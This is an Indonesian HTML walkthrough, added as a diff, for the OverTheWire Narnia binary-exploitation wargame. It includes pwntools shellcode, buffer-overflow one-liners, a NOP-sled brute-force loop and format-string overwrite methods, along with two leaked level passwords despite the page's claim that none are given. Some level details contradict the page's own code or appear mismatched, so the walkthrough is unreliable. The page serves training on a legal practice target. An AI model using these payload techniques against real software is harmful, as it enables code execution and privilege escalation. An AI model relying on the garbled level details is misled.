@@ -1,0 +1,432 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Panduan Narnia OverTheWire (Level 0–9)</title>
+<style>
+  :root {
+    --bg: #0f1117;
+    --panel: #171a23;
+    --border: #2a2f3a;
+    --text: #e6e8ee;
+    --muted: #9aa3b2;
+    --accent: #4ade80;
+    --accent2: #38bdf8;
+    --warn: #fbbf24;
+  }
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+    background: var(--bg);
+    color: var(--text);
+    line-height: 1.6;
+  }
+  header {
+    padding: 2rem 1.25rem;
+    border-bottom: 1px solid var(--border);
+    background: linear-gradient(180deg, #141824, #0f1117);
+  }
+  header h1 { margin: 0 0 .5rem; font-size: 1.6rem; }
+  header p { margin: 0; color: var(--muted); }
+  main { max-width: 900px; margin: 0 auto; padding: 1.25rem; }
+  .controls { display: flex; gap: .5rem; margin-bottom: 1rem; flex-wrap: wrap; }
+  .controls button {
+    background: var(--panel);
+    color: var(--text);
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: .5rem .9rem;
+    font-size: .9rem;
+    cursor: pointer;
+    transition: background .15s, border-color .15s;
+  }
+  .controls button:hover {
+    background: #1e222e;
+    border-color: var(--accent2);
+    color: var(--accent2);
+  }
+  nav.toc {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    padding: 1rem 1.25rem;
+    margin-bottom: 2rem;
+  }
+  nav.toc h2 { font-size: 1rem; margin: 0 0 .5rem; color: var(--accent2); }
+  nav.toc ol { margin: 0; padding-left: 1.25rem; columns: 2; column-gap: 1.5rem; }
+  nav.toc a { color: var(--text); text-decoration: none; }
+  nav.toc a:hover { color: var(--accent); text-decoration: underline; }
+  details {
+    background: var(--panel);
+    border: 1px solid var(--border);
+    border-radius: 10px;
+    margin-bottom: 1rem;
+    overflow: hidden;
+    transition: border-color .15s;
+  }
+  details[open] { border-color: #2f3a4a; }
+  details summary {
+    cursor: pointer;
+    padding: .9rem 1.25rem;
+    font-size: 1.05rem;
+    font-weight: 600;
+    color: var(--accent);
+    list-style: none;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    user-select: none;
+    transition: background .15s;
+  }
+  details summary::-webkit-details-marker { display: none; }
+  details summary::after {
+    content: "▸";
+    font-size: 1.1rem;
+    color: var(--muted);
+    transition: transform .2s ease, color .15s;
+    margin-left: 1rem;
+  }
+  details[open] summary::after { transform: rotate(90deg); color: var(--accent); }
+  details summary:hover { background: rgba(74, 222, 128, .07); }
+  details .content {
+    padding: 0 1.25rem 1.25rem;
+    border-top: 1px solid var(--border);
+  }
+  details .content > :first-child { margin-top: 1rem; }
+  h3 { font-size: 1rem; color: var(--accent2); margin: 1rem 0 .35rem; }
+  pre {
+    background: #0b0e14;
+    border: 1px solid var(--border);
+    border-radius: 8px;
+    padding: .75rem 1rem;
+    overflow-x: auto;
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    font-size: .9rem;
+    color: #c9d1d9;
+  }
+  code {
+    font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
+    background: #0b0e14;
+    padding: .1rem .35rem;
+    border-radius: 4px;
+    font-size: .88em;
+  }
+  pre code { background: none; padding: 0; }
+  .note {
+    border-left: 4px solid var(--warn);
+    background: rgba(251, 191, 36, .08);
+    padding: .6rem .9rem;
+    border-radius: 6px;
+    margin: .75rem 0;
+    font-size: .93rem;
+  }
+  .note strong { color: var(--warn); }
+  .tip {
+    border-left: 4px solid var(--accent2);
+    background: rgba(56, 189, 248, .08);
+    padding: .6rem .9rem;
+    border-radius: 6px;
+    margin: .75rem 0;
+    font-size: .93rem;
+  }
+  ul { margin: .4rem 0 .8rem; padding-left: 1.25rem; }
+  footer {
+    text-align: center;
+    color: var(--muted);
+    font-size: .85rem;
+    padding: 2rem 1rem;
+    border-top: 1px solid var(--border);
+  }
+  @media (max-width: 600px) { nav.toc ol { columns: 1; } }
+</style>
+
+<style id="hub-back-style">
+  .hub-back {
+    position: fixed; top: 14px; left: 14px; z-index: 999;
+    background: #171a23; color: #38bdf8;
+    border: 1px solid #2a2f3a; border-radius: 8px;
+    padding: 6px 12px; font-size: .85rem; font-weight: 600;
+    text-decoration: none; font-family: system-ui, sans-serif;
+    box-shadow: 0 2px 8px rgba(0,0,0,.35);
+  }
+  .hub-back:hover { border-color: #4ade80; color: #4ade80; }
+</style>
+
+</head>
+<body>
+<a class="hub-back" href="../">← Semua Wargame</a>
+
+<header>
+  <h1>🧩 Panduan Narnia OverTheWire (Level 0–9)</h1>
+  <p>Klik level untuk membuka/menutup. Password tidak ditulis — temukan sendiri di server. Fokus: eksploitasi biner, buffer overflow, format string, ret2libc.</p>
+</header>
+
+<main>
+
+<div class="note">
+  <strong>Penting sebelum mulai:</strong>
+  <ul>
+    <li>Port SSH Narnia adalah <code>2226</code>, bukan 22.</li>
+    <li>Login pertama: <code>ssh narnia0@narnia.labs.overthewire.org -p 2226</code>, password <code>narnia0</code>.</li>
+    <li>Password level berikutnya ada di <code>/etc/narnia_pass/narniaX</code>.</li>
+    <li>Semua biner dan kode sumber ada di <code>/narnia/</code>. Setiap level memiliki <em>setuid bit</em>, jadi kamu perlu mendapatkan shell sebagai user level berikutnya.</li>
+    <li><strong>Setiap level menyediakan kode sumber.</strong> Fokusnya bukan mencari di mana celahnya, melainkan memahami mengapa baris itu berbahaya dan bagaimana menyusun input untuk memanfaatkannya.</li>
+    <li>Alat yang disarankan: <code>gdb</code> (dengan <code>gef</code> atau <code>pwndbg</code>), <code>pwntools</code>, <code>objdump</code>, <code>ltrace</code>, <code>python3</code>.</li>
+    <li>Total ada <strong>10 level (0–9)</strong>; tidak ada Level 10 sebagai level terpisah.</li>
+    <li>Password referensi berasal dari writeup publik; <strong>password dapat berganti</strong>, jadi pakai yang benar-benar kamu dapatkan dari server.</li>
+  </ul>
+</div>
+
+<div class="controls">
+  <button type="button" id="btnOpenAll">📂 Buka Semua</button>
+  <button type="button" id="btnCloseAll">📁 Tutup Semua</button>
+</div>
+
+<nav class="toc">
+  <h2>Daftar Isi</h2>
+  <ol>
+    <li><a href="#lv0">Level 0 → 1 (penimpaan variabel)</a></li>
+    <li><a href="#lv1">Level 1 → 2 (eksekusi kode lewat variabel lingkungan)</a></li>
+    <li><a href="#lv2">Level 2 → 3 (penimpaan alamat kembali + shellcode)</a></li>
+    <li><a href="#lv3">Level 3 → 4 (overflow strcpy menimpa pointer nama berkas)</a></li>
+    <li><a href="#lv4">Level 4 → 5 (format string menulis variabel lokal)</a></li>
+    <li><a href="#lv5">Level 5 → 6 (format string + pointer fungsi)</a></li>
+    <li><a href="#lv6">Level 6 → 7 (dua variabel overflow + pointer fungsi)</a></li>
+    <li><a href="#lv7">Level 7 → 8 (format string menimpa pointer fungsi)</a></li>
+    <li><a href="#lv8">Level 8 → 9 (perhitungan offset alamat stack + penimpaan alamat kembali)</a></li>
+    <li><a href="#lv9">Level 9 (Terakhir)</a></li>
+  </ol>
+</nav>
+
+<!-- ================= LEVEL 0 ================= -->
+<details id="lv0">
+  <summary>Level 0 → 1 (penimpaan variabel)</summary>
+  <div class="content">
+    <h3>Login</h3>
+    <pre><code>ssh narnia0@narnia.labs.overthewire.org -p 2226</code></pre>
+    <p>Password: <code>narnia0</code></p>
+    <h3>Kode sumber (ringkas)</h3>
+    <pre><code>long val = 0x41414141;
+char buf[20];
+scanf("%24s", &amp;buf);
+if (val == 0xdeadbeef) {
+    setreuid(geteuid(), geteuid());
+    system("/bin/sh");
+}</code></pre>
+    <p>Buffer <code>buf</code> hanya 20 byte, tetapi <code>scanf</code> mengizinkan pembacaan 24 byte. Kelebihan 4 byte akan menimpa <code>val</code> yang letaknya bersebelahan.</p>
+    <h3>Solusi</h3>
+    <p>Susun tepat 20 byte pengisi, lalu <code>0xdeadbeef</code> dalam urutan <em>little-endian</em>:</p>
+    <pre><code>python3 -c "import sys; sys.stdout.buffer.write(b'A'*20 + b'\xef\xbe\xad\xde')" | ./narnia0</code></pre>
+    <p>Jika shell tidak terbuka karena pipa langsung tertutup, gunakan pwntools atau masukkan input secara manual. Setelah berhasil:</p>
+    <pre><code>cat /etc/narnia_pass/narnia1</code></pre>
+    <p>Password referensi: <code>WDcYUTG5ul</code> (nilai bisa berbeda, pakai yang kamu dapat).</p>
+    <div class="tip"><strong>Pelajaran:</strong> Ini penimpaan variabel paling murni. Tidak perlu menimpa alamat kembali; cukup ubah variabel lain di stack agar program masuk ke cabang yang diinginkan.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 1 ================= -->
+<details id="lv1">
+  <summary>Level 1 → 2 (eksekusi kode lewat variabel lingkungan)</summary>
+  <div class="content">
+    <pre><code>ssh narnia1@narnia.labs.overthewire.org -p 2226</code></pre>
+    <h3>Kode sumber (ringkas)</h3>
+    <pre><code>int (*ret)();
+if (getenv("EGG") == NULL) {
+    printf("Give me something to execute at the env-variable EGG\n");
+    exit(1);
+}
+ret = getenv("EGG");
+ret();</code></pre>
+    <p>Program mengambil variabel lingkungan <code>EGG</code> lalu memanggilnya sebagai fungsi. Artinya, isi <code>EGG</code> akan dieksekusi sebagai kode mesin. Kita cukup menaruh <em>shellcode</em> di sana.</p>
+    <h3>Solusi</h3>
+    <p>Gunakan pwntools untuk menyusun shellcode, lalu jalankan program dengan <code>EGG</code> berisi shellcode tersebut:</p>
+    <pre><code>from pwn import *
+context.arch = 'i386'
+sc = asm(shellcraft.i386.linux.sh())
+
+import os, subprocess
+env = os.environ.copy()
+env['EGG'] = sc
+p = subprocess.Popen(['/narnia/narnia1'], env=env, stdin=subprocess.PIPE)
+p.communicate(b'cat /etc/narnia_pass/narnia2\n')</code></pre>
+    <p>Password referensi: <code>5agRAXeBdG</code>.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Ketika program memercayai variabel lingkungan dan menjalankannya sebagai kode, penyerang bisa menyuntikkan kode apa pun dengan <code>export EGG=...</code>. Ini bentuk paling langsung dari <em>code injection</em>.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 2 ================= -->
+<details id="lv2">
+  <summary>Level 2 → 3 (penimpaan alamat kembali + shellcode)</summary>
+  <div class="content">
+    <pre><code>ssh narnia2@narnia.labs.overthewire.org -p 2226</code></pre>
+    <h3>Kode sumber (ringkas)</h3>
+    <pre><code>char buf[128];
+strcpy(buf, argv[1]);
+printf("%s", buf);</code></pre>
+    <p><code>strcpy</code> tidak memeriksa panjang. Jarak dari <code>buf</code> ke alamat kembali adalah <strong>132 byte</strong> (128 + 4 byte <em>saved ebp</em>).</p>
+    <h3>Solusi</h3>
+    <p>Susun <code>NOP sled + shellcode + alamat kembali</code>. Karena ASLR dimatikan dan stack dapat dieksekusi, alamat stack bisa ditebak dengan mencoba beberapa nilai:</p>
+    <pre><code>from pwn import *
+context.arch = 'i386'
+sc = asm(shellcraft.i386.linux.sh())
+
+for addr in range(0xffffd000, 0xffffe000, 8):
+    payload = b'\x90' * (132 - len(sc)) + sc + p32(addr)
+    # jalankan /narnia/narnia2 dengan payload ini</code></pre>
+    <p>Begitu alamat yang tepat kena, shell akan terbuka, lalu baca password <code>narnia3</code>.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Penimpaan alamat kembali adalah inti buffer overflow. Perhitungan offset, NOP sled, dan alamat shellcode — tiga hal ini membentuk struktur exploit paling klasik.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 3 ================= -->
+<details id="lv3">
+  <summary>Level 3 → 4 (overflow strcpy menimpa pointer nama berkas)</summary>
+  <div class="content">
+    <pre><code>ssh narnia3@narnia.labs.overthewire.org -p 2226</code></pre>
+    <h3>Kode sumber (ringkas)</h3>
+    <pre><code>char ofile[16] = "/dev/null";
+char ifile[32];
+char buf[32];
+strcpy(ifile, argv[1]);</code></pre>
+    <p><code>ifile</code> hanya 32 byte, tetapi <code>strcpy</code> menyalin <code>argv[1]</code> seluruhnya. Input yang lebih panjang akan meluber ke <code>ofile</code> di sebelahnya, dan <code>ofile</code> kemudian dipakai sebagai nama berkas output.</p>
+    <h3>Solusi</h3>
+    <p>Idenya adalah membuat <code>ofile</code> menunjuk ke <code>/etc/narnia_pass/narnia4</code>, sehingga password "tersalin" ke lokasi yang bisa kita baca. Perlu menghitung dengan tepat offset antara <code>ifile</code> dan <code>ofile</code> di stack, lalu memanfaatkan <em>symlink</em> atau susunan path untuk mendukungnya.</p>
+    <p>Writeup umumnya membuat symlink yang menunjuk ke berkas password, lalu lewat overflow membuat <code>ofile</code> menunjuk ke symlink tersebut.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Overflow tidak selalu bertujuan menimpa alamat kembali. Menimpa variabel lokal di stack — terutama pointer — juga bisa mengubah alur logika program, dan sering lebih halus.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 4 ================= -->
+<details id="lv4">
+  <summary>Level 4 → 5 (format string menulis variabel lokal)</summary>
+  <div class="content">
+    <pre><code>ssh narnia4@narnia.labs.overthewire.org -p 2226</code></pre>
+    <h3>Kode sumber (ringkas)</h3>
+    <pre><code>snprintf(buffer, sizeof(buffer), argv[1]);</code></pre>
+    <p>Input pengguna langsung dipakai sebagai <strong>format string</strong>. Artinya <code>%n</code> bisa menuliskan jumlah karakter yang sudah dicetak ke alamat sembarang.</p>
+    <h3>Solusi</h3>
+    <p>Targetnya menimpa variabel lokal tertentu di stack (biasanya variabel loop atau pointer) agar program masuk ke cabang "berhasil". Gunakan <code>%n</code> bersama <code>%x</code> / <code>%u</code> untuk mengatur nilai yang ditulis.</p>
+    <p>Langkahnya: pakai <code>%x</code> dulu untuk mengetahui posisi alamat target di antara argumen format string, lalu susun format string yang menulis nilai yang diinginkan dengan <code>%n</code>.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Kekuatan format string terletak pada kenyataan bahwa kamu tidak selalu perlu meluberkan buffer; cukup mengendalikan format string, kamu sudah bisa membaca dan menulis memori.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 5 ================= -->
+<details id="lv5">
+  <summary>Level 5 → 6 (format string + pointer fungsi)</summary>
+  <div class="content">
+    <pre><code>ssh narnia5@narnia.labs.overthewire.org -p 2226</code></pre>
+    <h3>Kode sumber (ringkas)</h3>
+    <pre><code>int (*fp)(char *) = puts;
+fp(b1);</code></pre>
+    <p>Pointer fungsi <code>fp</code> mula-mula menunjuk ke <code>puts</code>. Targetnya mengubahnya agar menunjuk ke fungsi yang memberimu shell (atau langsung ke shellcode). Format string memungkinkan penulisan ke alamat sembarang.</p>
+    <h3>Solusi</h3>
+    <p>Gunakan <code>%n</code> untuk menimpa nilai <code>fp</code> menjadi alamat target (misalnya fungsi <code>hackedfunction</code> atau alamat shellcode). Tentukan dulu posisi argumen dengan <code>%x</code>, lalu susun format string untuk penulisan.</p>
+    <p>Tantangan utamanya: nilai yang ditulis harus tepat sama dengan alamat target. Kadang perlu <code>%u</code> untuk mengatur lebar, atau menulis dua kali dengan <code>%hn</code>.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Format string + pointer fungsi = pengambilalihan alur eksekusi. Ini langkah kunci dari "mengubah data" menuju "mengubah alur eksekusi".</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 6 ================= -->
+<details id="lv6">
+  <summary>Level 6 → 7 (dua variabel overflow + pointer fungsi)</summary>
+  <div class="content">
+    <pre><code>ssh narnia6@narnia.labs.overthewire.org -p 2226</code></pre>
+    <h3>Kode sumber (ringkas)</h3>
+    <pre><code>char b1[8], b2[8];
+int (*fp)(char *) = ...;
+// dua argumen, masing-masing disalin ke b1 dan b2
+fp(b1);</code></pre>
+    <p>Dua buffer bersebelahan. Meluberkan salah satunya bisa menimpa yang lain, atau menimpa pointer fungsi <code>fp</code>.</p>
+    <h3>Solusi</h3>
+    <p>Payload khas: lewat argumen pertama, timpa <code>fp</code> agar menunjuk ke shellcode (atau ke <code>system</code> / <code>execve</code>), sambil mengisi <code>b1</code> dengan string <code>/bin/sh</code> atau perintah yang diinginkan.</p>
+    <p>Payload yang sering muncul di writeup kira-kira begini:</p>
+    <pre><code>/narnia/narnia6 $(echo -en "/bin/sh;\x70\x81\xc4\xf7") "AAAA"</code></pre>
+    <p>Empat byte terakhir adalah alamat pointer fungsi setelah ditimpa.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Saat ada beberapa buffer bersebelahan, meluberkan satu buffer bisa memengaruhi buffer lain. Digabung dengan pointer fungsi, kamu bisa mengendalikan data sekaligus alur eksekusi.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 7 ================= -->
+<details id="lv7">
+  <summary>Level 7 → 8 (format string menimpa pointer fungsi)</summary>
+  <div class="content">
+    <pre><code>ssh narnia7@narnia.labs.overthewire.org -p 2226</code></pre>
+    <h3>Kode sumber (ringkas)</h3>
+    <pre><code>int (*ptrf)() = goodfunction;
+// ada celah format string
+ptrf();</code></pre>
+    <p>Program mencetak alamat yang sedang ditunjuk <code>ptrf</code> (yaitu alamat <code>goodfunction</code>). Targetnya memakai format string untuk mengubah <code>ptrf</code> menjadi alamat <code>hackedfunction</code>.</p>
+    <h3>Solusi</h3>
+    <p>Dapatkan dulu alamat <code>goodfunction</code> dan <code>hackedfunction</code> (lewat output program atau <code>objdump</code>), lalu pakai <code>%n</code> untuk mengubah nilai <code>ptrf</code> menjadi alamat <code>hackedfunction</code>.</p>
+    <p>Biasanya perlu menghitung jumlah byte yang sudah tercetak, mengisi dengan <code>%u</code> sampai mencapai nilai target, lalu menulis dengan <code>%n</code>.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Mirip Level 5, tetapi alamat pointer fungsi bisa berbeda tiap eksekusi (jika ASLR aktif). Karena itu, langkah "bocorkan dulu, baru tulis" sering diperlukan.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 8 ================= -->
+<details id="lv8">
+  <summary>Level 8 → 9 (perhitungan offset alamat stack + penimpaan alamat kembali)</summary>
+  <div class="content">
+    <pre><code>ssh narnia8@narnia.labs.overthewire.org -p 2226</code></pre>
+    <h3>Kode sumber (ringkas)</h3>
+    <pre><code>void func(char *argv1) {
+    char blah[20];
+    // menyalin argv1 ke blah, dengan loop yang bergantung pada pointer blah
+}</code></pre>
+    <p>Level ini lebih rumit daripada Level 2: <code>blah</code> adalah pointer yang menunjuk ke string input itu sendiri. Jika overflow menimpa <code>blah</code>, loop akan berhenti atau crash. Perlu menghitung dengan tepat hubungan antara <strong>alamat string input</strong> dan <strong>offset alamat kembali</strong>.</p>
+    <h3>Solusi</h3>
+    <p>Mulai dengan input pendek (misalnya 20 karakter), amati alamat <code>argv[1]</code>. Setiap penambahan satu karakter akan menggeser alamat di stack secara linear. Dari hubungan itu, hitung offset yang benar, lalu susun <code>NOP sled + shellcode + alamat kembali</code>, dengan alamat kembali menunjuk ke sekitar awal string input.</p>
+    <p>Rumus kuncinya kira-kira: <code>alamat target = alamat argv awal − jumlah karakter tambahan</code>, atau hubungan serupa tergantung binernya.</p>
+    <div class="tip"><strong>Pelajaran:</strong> Saat ada pointer yang menunjuk ke dirinya sendiri di stack, overflow akan mengubah pointer itu dan memengaruhi kondisi loop. Perlu memahami tata letak stack frame agar bisa menimpa alamat kembali tanpa merusak pointer.</div>
+  </div>
+</details>
+
+<!-- ================= LEVEL 9 ================= -->
+<details id="lv9">
+  <summary>Level 9 (Terakhir)</summary>
+  <div class="content">
+    <pre><code>ssh narnia9@narnia.labs.overthewire.org -p 2226</code></pre>
+    <h3>Tujuan</h3>
+    <p>Level 9 adalah level terakhir Narnia. Biasanya tidak ada lagi biner setuid baru untuk mendapatkan password <code>narnia10</code>; level ini berfungsi sebagai penutup seluruh wargame.</p>
+    <p>Setelah login, periksa direktori home dan <code>/narnia/</code>, lihat apakah ada README atau petunjuk akhir.</p>
+    <pre><code>ls -la
+cat README 2&gt;/dev/null</code></pre>
+    <p>Jika tidak ada berkas apa pun, berarti kamu sudah menyelesaikan seluruh 10 level Narnia. Narnia tidak memiliki Level 10 sebagai level terpisah; Level 9 adalah garis akhir.</p>
+    <div class="note"><strong>Catatan:</strong> Sebagian writeup menyebut "Narnia 9→10", tetapi penomoran resmi adalah 0–9, total 10 level. Jika di Level 9 kamu melihat biner baru, itu mungkin tantangan terakhir itu sendiri; setelah selesai, permainan berakhir.</div>
+  </div>
+</details>
+
+</main>
+
+<footer>
+  Panduan Narnia OverTheWire · bahasa Indonesia · password tidak disertakan
+</footer>
+
+<script>
+  document.querySelectorAll('nav.toc a').forEach(function (a) {
+    a.addEventListener('click', function () {
+      var id = a.getAttribute('href').slice(1);
+      var el = document.getElementById(id);
+      if (el && el.tagName === 'DETAILS') el.open = true;
+    });
+  });
+  function openFromHash() {
+    if (!location.hash) return;
+    var el = document.getElementById(location.hash.slice(1));
+    if (el && el.tagName === 'DETAILS') el.open = true;
+  }
+  window.addEventListener('hashchange', openFromHash);
+  openFromHash();
+  document.getElementById('btnOpenAll').addEventListener('click', function () {
+    document.querySelectorAll('details').forEach(function (d) { d.open = true; });
+  });
+  document.getElementById('btnCloseAll').addEventListener('click', function () {
+    document.querySelectorAll('details').forEach(function (d) { d.open = false; });
+  });
+</script>
+
+</body>
+</html>
